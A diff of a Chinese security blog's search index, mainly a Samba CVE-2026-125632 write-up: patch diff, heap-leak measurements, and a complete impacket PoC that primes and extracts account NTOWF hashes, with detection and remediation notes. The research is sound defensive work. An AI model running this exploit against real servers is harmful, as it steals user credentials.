+<li><strong>IOC 当参考，不当判据。</strong> 公开 IOC 在 Bitdefender 的  <code>malware-ioc</code>  仓库  <code>2026_12-pendlock-iocs.csv</code> ，包含哈希和 build ID；但既然每个副本哈希都不同，IOC 主要用来回溯日志，不是拦截依据。</li>
+</ol>
+<div class="note success">
+<p>可量化的结论：loader 18,944 字节、unknown.ico 154 KB、stager 约 200 KB、implant 515 KB / 40 条命令、3 个 loader 版本 / 9 天、pending 间隔 14.6~25.4 秒、载荷阈值 256 字节、配置块 1,024 字节、keying 模式 4 种、HKDF 输出 32 字节 AES-256-GCM key。行为规则 6 条，10 条合成事件命中 7 次、4 条正常事件零误报。</p>
+</div>
+]]></content>
+      <categories>
+        <category>安全研究</category>
+      </categories>
+      <tags>
+        <tag>Pendlock</tag>
+        <tag>免杀对抗</tag>
+        <tag>环境密钥</tag>
+        <tag>恶意代码分析</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>把 34 GiB 的界面塞进 2 MiB：Proxmox spiceterm/vncterm 五连洞补丁逆推与 ASan 实测（CVE-2026-157312 系列）</title>
     <url>/2026/12/22/proxmox-console-spiceterm-int-wrap-cve-2026-157312-asan/</url>
     <content><![CDATA[<h2 id="从一个-2-mib-的-calloc-说起"><a class="anchor" href="#从一个-2-mib-的-calloc-说起">#</a> 从一个 2 MiB 的 calloc 说起</h2>
@@ -1902,198 +2203,6 @@
         <tag>CVE-2026-157310</tag>
         <tag>整数溢出</tag>
         <tag>ASan</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>CVE-2026-125632 补完：NTOWF 定向回捞、worker 编号指纹与 300 次 8 KiB 采样</title>
-    <url>/2026/12/22/samba-svcctl-cve-2026-125632-ntowf-priming/</url>
-    <content><![CDATA[<h2 id="cve-2026-125632-补完ntowf-定向回捞-worker-编号指纹与-300-次-8-kib-采样"><a class="anchor" href="#cve-2026-125632-补完ntowf-定向回捞-worker-编号指纹与-300-次-8-kib-采样">#</a> CVE-2026-125632 补完：NTOWF 定向回捞、worker 编号指纹与 300 次 8 KiB 采样</h2>
-<p>12 月 17 日 Samba 的安全更新里，CVE-2026-125632（CVSS 9.8）是那种越看越像送分题的洞：匿名连上 IPC$、开 svcctl 管道、发一条  <code>cbBufSize=8192</code>  的 QueryServiceStatusEx，回包前 36 字节是正经的 SERVICE_STATUS_PROCESS，后面 8156 字节是 rpcd_classic（root、多客户端共享）的进程堆。上一篇复现把根因和 offered 边界走通了，顺手把 &quot;错误口令 prime 出账号 NTOWF&quot; 这招记成了在 4.22.11 上不复现的负样本 ——25 次 prime、75 条回包、0 命中。</p>
-<p>我把这个负样本当假设又做了一遍：同样的 Debian 13、同样的 4.22.11+dfsg-0+deb13u1、同样的本地 tdbsam 账号。结果是打出来了。三次复验分别在第 1 轮、第 2 轮、第 0 轮命中，换个账号在第三轮又中了一次；16 字节 NTOWF 在 8 KiB 回包里的偏移分别是 5651、7299、2099、7299。同样一套版本，差别只在打点方式：三条泄漏连接分别钉住不同 worker，按 worker 轮流发 prime，每轮把三条连接都看一眼。顺手还把 300 次连续调用的窗口形状量了出来，一起记在下面。</p>
-<a id="more"></a>
-<h2 id="补丁-diff指针被换短长度没跟着缩"><a class="anchor" href="#补丁-diff指针被换短长度没跟着缩">#</a> 补丁 diff：指针被换短，长度没跟着缩</h2>
-<p>先看 4.22.11 u1 的  <code>_svcctl_QueryServiceStatusEx()</code>  原文：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">/* source3/rpc_server/svcctl/srv_svcctl_nt.c —— 4.22.11+dfsg-0+deb13u1 */</span></span><br><span class="line"><span class="class"><span class="keyword">struct</span> <span class="title">SERVICE_STATUS_PROCESS</span> <span class="title">svc_stat_proc</span>;</span>      <span class="comment">/* 没有清零 */</span></span><br><span class="line">DATA_BLOB blob;</span><br><span class="line"><span class="keyword">uint32_t</span> buffer_size;</span><br><span class="line">...</span><br><span class="line">info-&gt;ops-&gt;service_status(info-&gt;name, &amp;svc_stat_proc.status);</span><br><span class="line">svc_stat_proc.process_id = getpid();</span><br><span class="line">ndr_push_struct_blob(&amp;blob, p-&gt;mem_ctx, &amp;svc_stat_proc,</span><br><span class="line">                     (<span class="keyword">ndr_push_flags_fn_t</span>)ndr_push_SERVICE_STATUS_PROCESS); <span class="comment">/* 36 字节 */</span></span><br><span class="line">r-&gt;out.buffer = blob.data;                     <span class="comment">/* ← 把 stub 按 offered 分配的大缓冲一脚踢开 */</span></span><br><span class="line">buffer_size = <span class="keyword">sizeof</span>(struct SERVICE_STATUS_PROCESS);      <span class="comment">/* 36 */</span></span><br><span class="line">...</span><br><span class="line">buffer_size += buffer_size % <span class="number">4</span>;</span><br><span class="line">*r-&gt;out.needed = (buffer_size &gt; r-&gt;in.offered) ? buffer_size : r-&gt;in.offered;</span><br><span class="line"><span class="keyword">if</span> (buffer_size &gt; r-&gt;in.offered) <span class="keyword">return</span> WERR_INSUFFICIENT_BUFFER;</span><br><span class="line"><span class="keyword">return</span> WERR_OK;</span><br></pre></td></tr></table></figure>
-<p>看懂它只需要记住 NDR 服务端 stub 的顺序：handler 被调用之前，stub 已经按  <code>r-&gt;in.offered</code>  分配好  <code>r-&gt;out.buffer</code> （实测修好的版本尾部全零，说明它是 talloc_zero）。handler 把这个指针换成了只有 36 字节的  <code>blob.data</code> ，可  <code>*r-&gt;out.needed</code>  仍然按  <code>max(36, offered)</code>  算，客户端要 8192 就是 8192。等 marshaller 回来序列化时，它照着  <code>needed</code>  从新指针往后读 8192 字节：前 36 字节是真的结构体，后面的 8156 字节就是这块 blob 之后堆里长什么样算什么。</p>
-<p>修好的版本（4.25.4，以及 Debian 回移到 4.22 分支的 deb13u3）改成了这样：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">/* 4.25.4 / 4.22.11+dfsg-0+deb13u3 */</span></span><br><span class="line"><span class="class"><span class="keyword">struct</span> <span class="title">SERVICE_STATUS_PROCESS</span> <span class="title">svc_stat_proc</span> = &#123;</span>&#125;;</span><br><span class="line">DATA_BLOB blob = &#123;&#125;;</span><br><span class="line">...</span><br><span class="line">buffer_size = blob.length;</span><br><span class="line">...</span><br><span class="line"><span class="keyword">if</span> (blob.length &gt; r-&gt;in.offered) <span class="keyword">return</span> WERR_INSUFFICIENT_BUFFER;</span><br><span class="line"><span class="built_in">memcpy</span>(r-&gt;out.buffer, blob.data, blob.length);</span><br><span class="line">data_blob_free(&amp;blob);</span><br></pre></td></tr></table></figure>
-<p>一句话：别换指针，把 blob 拷回 stub 那片 8192 字节的零缓冲里。同一次安全发布还顺手补了  <code>svcctl list</code>  非默认配置下才摸得到的两个 28 字节小漏（EnumServicesStatusW 的堆、QueryServiceStatusEx 的栈），补丁分别是  <code>talloc_zero_array</code>  和  <code>svc_stat_proc = &#123;&#125;</code> 。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797977467546-lgvbj-fig1_mech.png?v=3" alt="CVE-2026-125632 指针替换导致的越界读" /></p>
-<h2 id="一个版本号两种命运"><a class="anchor" href="#一个版本号两种命运">#</a> 一个版本号，两种命运</h2>
-<p>Debian 13 这一轮给了个很典型的坑：发行版自带的是  <code>4.22.11+dfsg-0+deb13u1</code> （trixie 原版），12-17 之后 trixie-security 出的  <code>4.22.11+dfsg-0+deb13u3</code>  已经把 Samba 那 51 个补丁（含 CVE-2026-125632 的三个提交）回移进了 4.22 分支。</p>
-<p>同一份 smb.conf、同一条 8192 请求：u3 回来的是 8192 字节尾数全 0（我连打 10 次，次次 0 非零），u1 回来结构体之后立刻 1467 个非零字节。Samba 官方公告修了 4.25.4 / 4.24.11 / 4.23.15，4.22 分支已经 EOL—— 但 &quot;EOL 分支 = 有洞&quot; 和 &quot;新包 = 修好了&quot; 这两句都不能盲信，得看包后缀是  <code>+deb13u1</code>  还是  <code>+deb13u3</code> ；只看  <code>smbd --version</code>  两边长的一模一样。</p>
-<div class="note warning">
-<p>搭靶场时还有两个小坑，第一秒就会撞上：</p>
-<ul>
-<li><strong>TMPDIR</strong>：匿名 SMB 会话能登进去（日志里 ANONYMOUS LOGON 成功），但连 IPC$ 时  <code>chdir_current_service</code>  失败，直接  <code>NT_STATUS_ACCESS_DENIED</code> （0xc0000022）。原因是  <code>lp_add_ipc()</code>  把 IPC$ 的 path 设成了  <code>tmpdir()</code> ，而我的 shell 里 TMPDIR 指向 nobody 进不去的目录。起 smbd 前  <code>cd /tmp &amp;&amp; TMPDIR=/tmp</code>  就好。</li>
-<li><strong>不要设  <code>rpc_server:svcctl = embedded</code> </strong>：那是 4.16 之前的模式，svcctl 会在每个连接自己的 smbd 子进程里跑 —— 能漏，但漏的是那个单连接进程的堆，量级完全不同（下面有对比）。</li>
-</ul>
-</div>
-<h2 id="300-次采样窗口里是复用残渣"><a class="anchor" href="#300-次采样窗口里是复用残渣">#</a> 300 次采样：窗口里是 &quot;复用残渣&quot;</h2>
-<p>在默认的 rpcd_classic 模式下（ <code>map to guest = Bad User</code> 、 <code>restrict anonymous = 0</code> ），一条匿名连接连打 300 次  <code>QueryServiceStatusEx(cbBufSize=8192)</code> ，把 300 条回包全部存下来：</p>
-<table>
-<thead>
-<tr>
-<th>模式</th>
-<th style="text-align:right">36B 之后非零（均值）</th>
-<th style="text-align:right">min</th>
-<th style="text-align:right">max</th>
-<th style="text-align:right">300 条里不同的回包</th>
-<th style="text-align:right">每条里的规范指针</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>rpcd_classic（4.16+ 默认）</td>
-<td style="text-align:right">1954.7</td>
-<td style="text-align:right">1931</td>
-<td style="text-align:right">2003</td>
-<td style="text-align:right">85</td>
-<td style="text-align:right">221.9</td>
-</tr>
-<tr>
-<td>svcctl = embedded</td>
-<td style="text-align:right">601.5</td>
-<td style="text-align:right">575</td>
-<td style="text-align:right">771</td>
-<td style="text-align:right">91</td>
-<td style="text-align:right">33.8</td>
-</tr>
-</tbody>
-</table>
-<ul>
-<li>8156 个尾部偏移里，584 个在 300 次里次次非零，3391 个（41.6%）至少非零过一次。剩下的位置一直为 0。</li>
-<li>300 条回包只有 85 条互不相同（72% 重复）—— 同一个 worker 的堆状态在反复被复用，窗口里的东西更像 &quot;上一批 talloc 分配留下的残渣&quot;，不是随机内存。</li>
-<li>每条回包里有 221.9 个 8 字节对齐的规范地址（0x55…/0x7f…，min 203 max 226）。ASLR 一圈都不用绕，里面还夹着整段  <code>/etc/passwd</code> （getpwnam 的缓冲区）。</li>
-<li>结构体 offset 28 的  <code>process_id</code>  就是  <code>getpid()</code>  填的 worker 进程号：实测 242394 / 244729 / 244739 / 244745 / 247413…… 一条回包自带 &quot;我是哪个 worker 给的&quot;。</li>
-</ul>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797977493491-o7mkt-fig2_heat.png?v=3" alt="300 次 8192 字节回包的逐字节非零图" /></p>
-<p>embedded 模式的对比值得单独说：均值 601 对 1955，指针 34 对 222。如果有人按 4 号 提示的 &quot;In 4.16 前 svcctl 在 smbd 里&quot; 去搭一个 embedded 的靶场来估 &quot;这洞能漏多少&quot;，会把严重性看轻一大截。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797977502803-u0tt1-fig4_ptr.png?v=3" alt="一次 8 KiB 回复里能捡到多少地址" /></p>
-<p>offered 的边界扫描和上一篇的结论一致： <code>offered &lt; 36</code>  回  <code>WERR_INSUFFICIENT_BUFFER</code> （0x7a）、 <code>needed=36</code> ，零泄漏； <code>offered=36</code>  回 WERR_OK； <code>37</code>  的尾部也全是 0——<strong> 只打 37 字节的检测脚本在漏洞版上会给出 &quot;已修复&quot; 的假阴性</strong>，40 才看到第 1 个非零字节，要看堆内容得 8192。这里补一组我这边的均值：512 → 67，1024 → 40.8（浮动很大），2048 → 197，4096 → 877，8192 → 1983。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797977498769-td70f-fig3_sweep.png?v=3" alt="offered 边界实测" /></p>
-<h2 id="assoc_group-的高-16-位-worker-编号"><a class="anchor" href="#assoc_group-的高-16-位-worker-编号">#</a> assoc_group 的高 16 位 = worker 编号</h2>
-<p>rpcd_classic 不止一个 worker：这一轮我这里有 worker-index 0/1/2 三个 pid 不同的进程。每条泄漏连接 bind 时会拿到一个  <code>assoc_group</code> ，我把它和回包里  <code>process_id</code>  对了一下：</p>
-<table>
-<thead>
-<tr>
-<th>连接</th>
-<th style="text-align:right">assoc_group</th>
-<th style="text-align:right">高 16 位</th>
-<th style="text-align:right">回包里的 worker pid</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>conn0</td>
-<td style="text-align:right">0x00730d</td>
-<td style="text-align:right">0</td>
-<td style="text-align:right">244729</td>
-</tr>
-<tr>
-<td>conn1</td>
-<td style="text-align:right">0x011d64</td>
-<td style="text-align:right">1</td>
-<td style="text-align:right">244739</td>
-</tr>
-<tr>
-<td>conn2</td>
-<td style="text-align:right">0x021ca6</td>
-<td style="text-align:right">2</td>
-<td style="text-align:right">244745</td>
-</tr>
-<tr>
-<td>另一轮</td>
-<td style="text-align:right">0x00006d3e / 0x0001fcb5 / 0x0000ad2a / 0x000251dc</td>
-<td style="text-align:right">0 / 1 / 0 / 2</td>
-<td style="text-align:right">—</td>
-</tr>
-</tbody>
-</table>
-<p>源码里就是这么编的： <code>assoc_group-&gt;id = (((uint32_t)worker_index) &lt;&lt; 16) | id;</code> （ <code>source3/rpc_server/rpc_worker_dcerpc.c</code> ，4.25.1 明文；4.22.11 上实测高 16 位和 worker pid 也一一对得上）。这条小知识有两个用处：一是单看一条回包里的  <code>process_id</code>  就知道自己在跟哪个 worker 打交道，不用猜；二是发  <code>bind</code>  时可以把某个泄漏连接的 assoc_group 原样填进去，dcerpcd 就会把这次 bind 往那个 worker 上送。</p>
-<div class="note info">
-<p>两个实测的小脾气：拿一条全新连接、匿名 bind 硬套别人的 assoc_group，会被回  <code>Bind context rejected: reason_not_specified</code> ；换成带 NTLM 认证的 prime bind 反而能进到 worker 里做密码校验（校验失败在 bind_nak 里，impacket 的  <code>dce.bind()</code>  不读它，所以屏上看着像 &quot;bind ok&quot;）。</p>
-</div>
-<h2 id="定向回捞-ntowf4-次复验0~3-轮出"><a class="anchor" href="#定向回捞-ntowf4-次复验0~3-轮出">#</a> 定向回捞 NTOWF：4 次复验，0~3 轮出</h2>
-<p>做法（自写脚本，90 行左右，贴在后面）：</p>
-<ol>
-<li>匿名开 3 条泄漏连接，记下每条  <code>assoc_group</code>  和回包里的  <code>process_id</code> —— 覆盖到几个 worker 算几个。</li>
-<li>挑一条连接，把它的  <code>assoc_group</code>  塞进一次新的 bind；RPC 层用  <code>victim + 错口令</code>  走 NTLM（SMB 层还是匿名）。密码校验会把 victim 的 NTOWF 从 passdb 读进这个 worker 的进程内存。</li>
-<li>立刻在三条连接上各打一发 8192 的泄漏，在回包里搜那 16 字节 NTOWF。</li>
-<li>没中就换下一条连接，再转一圈。</li>
-</ol>
-<p>四轮复验的命中记录：</p>
-<table>
-<thead>
-<tr>
-<th>复验</th>
-<th style="text-align:right">账号</th>
-<th style="text-align:right">第几轮</th>
-<th>命中的连接</th>
-<th style="text-align:right">偏移</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>1</td>
-<td style="text-align:right">victim1</td>
-<td style="text-align:right">第 1 轮</td>
-<td>conn2</td>
-<td style="text-align:right">5651</td>
-</tr>
-<tr>
-<td>2</td>
-<td style="text-align:right">victim1</td>
-<td style="text-align:right">第 2 轮</td>
-<td>conn1</td>
-<td style="text-align:right">7299</td>
-</tr>
-<tr>
-<td>3</td>
-<td style="text-align:right">victim1</td>
-<td style="text-align:right">第 0 轮</td>
-<td>conn0（pid 244729）</td>
-<td style="text-align:right">2099</td>
-</tr>
-<tr>
-<td>4</td>
-<td style="text-align:right">victim2</td>
-<td style="text-align:right">第 3 轮</td>
-<td>conn2</td>
-<td style="text-align:right">7299</td>
-</tr>
-</tbody>
-</table>
-<p>命中的那一段长这样（截  <code>offset-96</code>  到  <code>offset+64</code> ）：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">... 76696374696d3100 09000000 53414d42414c4142 00 ...</span><br><span class="line">    v  i  c  t  i  m  1  \0        S  A  M  B  A  L  A  B</span><br><span class="line">... e8030000 0102000000000000 10000000 91a317a6 …（其余 12 字节略）...</span><br><span class="line">                        ^^^^ 长度 16        ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^</span><br></pre></td></tr></table></figure>
-<p><code>victim1</code>  的 UTF-16LE 名字、NetBIOS 域名  <code>SAMBALAB</code> ，紧跟着  <code>01020000 00000000 10000000</code>  和 16 字节 NTOWF—— 和公开 PoC 里记的 SAMR entry 模式一模一样。哈希值我用  <code>MD4(UTF-16LE 口令)</code>  在离线算过，完全对得上（按红线只留 NTOWF 前 4 字节  <code>0x91a317a6</code> ，余下 12 字节略）。</p>
-<h2 id="为什么是时有时无一个负样本的合理解释"><a class="anchor" href="#为什么是时有时无一个负样本的合理解释">#</a> 为什么是 &quot;时有时无&quot;：一个负样本的合理解释</h2>
-<p>这一轮我做过一个对照：单条连接（assoc_group 0x4b75，worker 0），按它自己的 assoc_group prime 一次，随后连打 40 发泄漏 ——0 命中；再新开两条连接各打 20 发，也是 0。而三条连接轮询的那次，第 0 轮就打中了同一条连接（pid 对得上，offset 2099）。</p>
-<p>差别不在版本，在窗口：8 KiB 的尾部不是固定内容，是  <code>p-&gt;mem_ctx</code>  这块 talloc pool 上一次请求留下的残渣。某一次分配正好把 NTOWF 那 16 字节挤到 blob 后面 8 KiB 里，你就能看见；被别的请求的分配盖过去了，就什么都没了。所以 &quot;打一次没有&quot; 什么都不说明，得换 worker、换轮次撞 —— 我这几轮里 prime 命中的连接有时候和被钉的 assoc_group 是同一条（round 0、conn0），有时候又不是（round 1 落在 conn2），说明 4.22.11 的钉选不是硬保证。</p>
-<p>上一篇的 75 条 0 命中，大概率也是这个原因：25 次 prime 全钉同一个 assoc_group、每次只打 3 条泄漏，如果那 3 条连接没落在被 prime 的 worker 上，就只能靠运气。把覆盖扩到 3 个 worker、每轮把 3 条都看一眼，这一轮四次复验全都 0~3 轮出。<strong>负样本是有条件的负样本，别急着写成 &quot;在 4.22.11 上不复现&quot;。</strong></p>
-<h2 id="检测与修复"><a class="anchor" href="#检测与修复">#</a> 检测与修复</h2>
-<ul>
-<li>升到 4.25.4 / 4.24.11 / 4.23.15，或 Debian 的  <code>4.22.11+dfsg-0+deb13u3</code> 。</li>
-<li>暂时升不了： <code>restrict anonymous = 2</code>  断掉匿名入口（任何有账号的人还能打）；同时把 139/445 收进可信网段。</li>
-<li>日志侧：prime 那一步会在 smbd/worker 日志里留一条  <code>Auth: [DCE/RPC,(null)] user []\[victim] ... status [NT_STATUS_WRONG_PASSWORD]</code> （事件 4625，serviceDescription=DCE/RPC）。匿名会话 + DCE/RPC 认证失败 + 紧接着 svcctl 调用，这条组合值得进告警。默认 log level 0~3 下，纯泄漏请求本身不留痕。</li>
-<li>自查别打 37 字节（见上）；直接 8192 看 36 字节之后有没有非零。</li>
-<li>已经怀疑被打过：改密码不够，机器账号密码、AD 域的 krbtgt 要连换两次（公告原话）。</li>
-</ul>
-<h2 id="最小-poc"><a class="anchor" href="#最小-poc">#</a> 最小 PoC</h2>
-<p>只依赖 impacket，全程匿名 SMB + svcctl； <code>victim</code>  的 NTOWF 要自己从  <code>smbpasswd</code> / <code>pdbedit</code>  那边事先算好做自检（真实攻击里不需要知道它）。</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment">#!/usr/bin/env python3</span></span><br><span class="line"><span class="comment"># CVE-2026-125632 lab PoC: 匿名 svcctl 泄漏 + 用错口令 NTLM bind 把账号 NTOWF 引到堆里再捞回来</span></span><br><span class="line"><span class="comment"># 仅供授权靶场。Debian 13 samba 4.22.11+dfsg-0+deb13u1, rpc_server:svcctl = rpcd_classic（默认）</span></span><br><span class="line"><span class="keyword">import</span> struct, binascii, sys</span><br><span class="line"><span class="keyword">from</span> impacket.dcerpc.v5 <span class="keyword">import</span> transport, scmr, rpcrt</span><br><span class="line"><span class="keyword">from</span> impacket.dcerpc.v5.rpcrt <span class="keyword">import</span> RPC_C_AUTHN_WINNT, RPC_C_AUTHN_LEVEL_PKT_INTEGRITY</span><br><span class="line"></span><br><span class="line">HOST = <span class="string">&quot;127.0.0.1&quot;</span>          <span class="comment"># 靶机（只绑 loopback 的 smbd / samba-dcerpcd）</span></span><br><span class="line">_ACK = &#123;<span class="string">&quot;ag&quot;</span>: <span class="literal">None</span>, <span class="string">&quot;pin&quot;</span>: <span class="literal">None</span>&#125;</span><br><span class="line"></span><br><span class="line">_A = rpcrt.MSRPCBindAck</span><br><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">Ack</span>(<span class="params">_A</span>):</span></span><br><span class="line">    <span class="function"><span class="keyword">def</span> <span class="title">__init__</span>(<span class="params">self, data=None, alignment=<span class="number">0</span></span>):</span></span><br><span class="line">        super().__init__(data, alignment)</span><br><span class="line">        <span class="keyword">if</span> data <span class="keyword">is</span> <span class="keyword">not</span> <span class="literal">None</span>:</span><br><span class="line">            _ACK[<span class="string">&quot;ag&quot;</span>] = self[<span class="string">&quot;assoc_group&quot;</span>]</span><br><span class="line"></span><br><span class="line">_B = rpcrt.MSRPCBind</span><br><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">Bind</span>(<span class="params">_B</span>):</span></span><br><span class="line">    <span class="function"><span class="keyword">def</span> <span class="title">__init__</span>(<span class="params">self, data=None, alignment=<span class="number">0</span></span>):</span></span><br><span class="line">        super().__init__(data, alignment)</span><br><span class="line">        <span class="keyword">if</span> data <span class="keyword">is</span> <span class="literal">None</span> <span class="keyword">and</span> _ACK[<span class="string">&quot;pin&quot;</span>] <span class="keyword">is</span> <span class="keyword">not</span> <span class="literal">None</span>:</span><br><span class="line">            self[<span class="string">&quot;assoc_group&quot;</span>] = _ACK[<span class="string">&quot;pin&quot;</span>]</span><br><span class="line"></span><br><span class="line">rpcrt.MSRPCBindAck, rpcrt.MSRPCBind = Ack, Bind</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">leak_conn</span>():</span></span><br><span class="line">    r = transport.DCERPCTransportFactory(<span class="string">r&quot;ncacn_np:%s[\pipe\svcctl]&quot;</span> % HOST)</span><br><span class="line">    r.set_credentials(<span class="string">&quot;&quot;</span>, <span class="string">&quot;&quot;</span>, <span class="string">&quot;&quot;</span>, <span class="string">&quot;&quot;</span>, <span class="string">&quot;&quot;</span>)            <span class="comment"># 匿名 SMB 会话</span></span><br><span class="line">    d = r.get_dce_rpc(); d.connect(); d.bind(scmr.MSRPC_UUID_SCMR)</span><br><span class="line">    hscm = scmr.hROpenSCManagerW(d, dwDesiredAccess=scmr.SC_MANAGER_CONNECT)[<span class="string">&quot;lpScHandle&quot;</span>]</span><br><span class="line">    hsvc = scmr.hROpenServiceW(d, hscm, <span class="string">&quot;Spooler\x00&quot;</span>,</span><br><span class="line">                               dwDesiredAccess=scmr.SERVICE_QUERY_STATUS)[<span class="string">&quot;lpServiceHandle&quot;</span>]</span><br><span class="line">    <span class="keyword">return</span> d, hsvc, _ACK[<span class="string">&quot;ag&quot;</span>]</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">qssx</span>(<span class="params">dce, hsvc, offered=<span class="number">8192</span></span>):</span></span><br><span class="line">    req = scmr.RQueryServiceStatusEx()</span><br><span class="line">    req[<span class="string">&quot;hService&quot;</span>] = hsvc; req[<span class="string">&quot;InfoLevel&quot;</span>] = <span class="number">0</span>; req[<span class="string">&quot;cbBufSize&quot;</span>] = offered</span><br><span class="line">    dce.call(req.opnum, req)</span><br><span class="line">    raw = dce.recv()</span><br><span class="line">    n = struct.unpack_from(<span class="string">&quot;&lt;I&quot;</span>, raw, <span class="number">0</span>)[<span class="number">0</span>]</span><br><span class="line">    pid = struct.unpack_from(<span class="string">&quot;&lt;I&quot;</span>, raw, <span class="number">4</span> + <span class="number">28</span>)[<span class="number">0</span>]   <span class="comment"># SERVICE_STATUS_PROCESS.process_id</span></span><br><span class="line">    <span class="keyword">return</span> raw[<span class="number">4</span>:<span class="number">4</span> + n], pid</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">prime</span>(<span class="params">victim, ag</span>):</span></span><br><span class="line">    <span class="string">&quot;&quot;&quot;错口令 NTLM RPC bind（SMB 层仍匿名），assoc_group 钉到 ag 对应的 worker&quot;&quot;&quot;</span></span><br><span class="line">    _ACK[<span class="string">&quot;pin&quot;</span>] = ag</span><br><span class="line">    <span class="keyword">try</span>:</span><br><span class="line">        r = transport.DCERPCTransportFactory(<span class="string">r&quot;ncacn_np:%s[\pipe\svcctl]&quot;</span> % HOST)</span><br><span class="line">        r.set_credentials(<span class="string">&quot;&quot;</span>, <span class="string">&quot;&quot;</span>, <span class="string">&quot;&quot;</span>, <span class="string">&quot;&quot;</span>, <span class="string">&quot;&quot;</span>)</span><br><span class="line">        d = r.get_dce_rpc()</span><br><span class="line">        d.set_credentials(victim, <span class="string">&quot;WrongPassword!0&quot;</span>, <span class="string">&quot;&quot;</span>, <span class="string">&quot;&quot;</span>, <span class="string">&quot;&quot;</span>)</span><br><span class="line">        d.set_auth_type(RPC_C_AUTHN_WINNT)</span><br><span class="line">        d.set_auth_level(RPC_C_AUTHN_LEVEL_PKT_INTEGRITY)</span><br><span class="line">        <span class="keyword">try</span>:</span><br><span class="line">            d.connect(); d.bind(scmr.MSRPC_UUID_SCMR)</span><br><span class="line">        <span class="keyword">except</span> Exception:</span><br><span class="line">            <span class="keyword">pass</span></span><br><span class="line">    <span class="keyword">finally</span>:</span><br><span class="line">        _ACK[<span class="string">&quot;pin&quot;</span>] = <span class="literal">None</span></span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">main</span>():</span></span><br><span class="line">    victim = sys.argv[<span class="number">1</span>]; want = binascii.unhexlify(sys.argv[<span class="number">2</span>])</span><br><span class="line">    conns = []</span><br><span class="line">    <span class="keyword">for</span> _ <span class="keyword">in</span> range(<span class="number">3</span>):</span><br><span class="line">        d, h, ag = leak_conn()</span><br><span class="line">        _, pid = qssx(d, h)</span><br><span class="line">        conns.append((d, h, ag, pid))</span><br><span class="line">        print(<span class="string">&quot;conn ag=0x%06x worker=%d pid=%d&quot;</span> % (ag, ag &gt;&gt; <span class="number">16</span>, pid))</span><br><span class="line">    <span class="keyword">for</span> rd <span class="keyword">in</span> range(<span class="number">12</span>):</span><br><span class="line">        i = rd % <span class="number">3</span></span><br><span class="line">        prime(victim, conns[i][<span class="number">2</span>])</span><br><span class="line">        <span class="keyword">for</span> j, (d, h, ag, pid) <span class="keyword">in</span> enumerate(conns):</span><br><span class="line">            buf, _ = qssx(d, h)</span><br><span class="line">            off = buf.find(want)</span><br><span class="line">            <span class="keyword">if</span> off &gt;= <span class="number">0</span>:</span><br><span class="line">                print(<span class="string">&quot;round %d: %s NTOWF at offset %d on conn %d (pid %d)&quot;</span></span><br><span class="line">                      % (rd, victim, off, j, pid))</span><br><span class="line">                <span class="keyword">return</span> <span class="number">0</span></span><br><span class="line">    print(<span class="string">&quot;not found in 12 rounds&quot;</span>)</span><br><span class="line">    <span class="keyword">return</span> <span class="number">1</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> __name__ == <span class="string">&quot;__main__&quot;</span>:</span><br><span class="line">    sys.exit(main())</span><br></pre></td></tr></table></figure>
-<p>用法： <code>python3 poc.py victim1 &lt;NTOWF 的 32 位 hex&gt;</code> 。跑起来先看三行  <code>conn ag=... worker=... pid=...</code>  确认覆盖了几个 worker，然后等  <code>round N: ... NTOWF at offset ...</code>  那一行。</p>
-<h2 id="最后"><a class="anchor" href="#最后">#</a> 最后</h2>
-<p>这个洞的简单之处已经被说烂了（匿名、8192、回包自带 8156 字节堆），容易踩的反而是细节：版本后缀、TMPDIR、embedded 会把泄漏量砍到三分之一、以及 &quot;一个负样本&quot; 有多不值钱。300 次采样的数据放在这里，谁要接着挖 NTOWF 或者 session key 的窗口，可以直接拿去对比。</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>Samba</tag>
-        <tag>CVE-2026-125632</tag>
-        <tag>堆越界读</tag>
-        <tag>DCE/RPC</tag>
       </tags>
   </entry>
   <entry>
@@ -2332,6 +2441,198 @@
 <p><strong>坑二： <code>/usr/libexec/samba/samba-dcerpcd</code>  和 smbd 里编译死的  <code>/usr/lib/x86_64-linux-gnu/samba</code>  对不上。</strong> dcerpcd 起不来的时候，所有管道访问还是 access denied，看着像权限问题，其实是找不到 helper。我手工做了几个软链接才把 dcerpcd 和 5 个 rpcd_classic 拉起来。</p>
 <p><strong>坑三：impacket 的  <code>dce.bind()</code>  在口令错误时不抛异常。</strong> 它发完最后一轮 NTLM 报文就 return，服务端的 bind_nak 根本没读，屏幕上会打印 &quot;BIND SUCCEEDED (unexpected!)&quot;—— 其实认证早就失败了，别被它骗。</p>
 <p>参考：Samba 安全公告 CVE-2026-125632、Samba bug #16247、Debian 安全跟踪页（samba 4.22.11+dfsg-0+deb13u3 changelog）、公开 PoC 仓库 Dannners/CVE-2026-125632_POC。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>Samba</tag>
+        <tag>CVE-2026-125632</tag>
+        <tag>堆越界读</tag>
+        <tag>DCE/RPC</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>CVE-2026-125632 补完：NTOWF 定向回捞、worker 编号指纹与 300 次 8 KiB 采样</title>
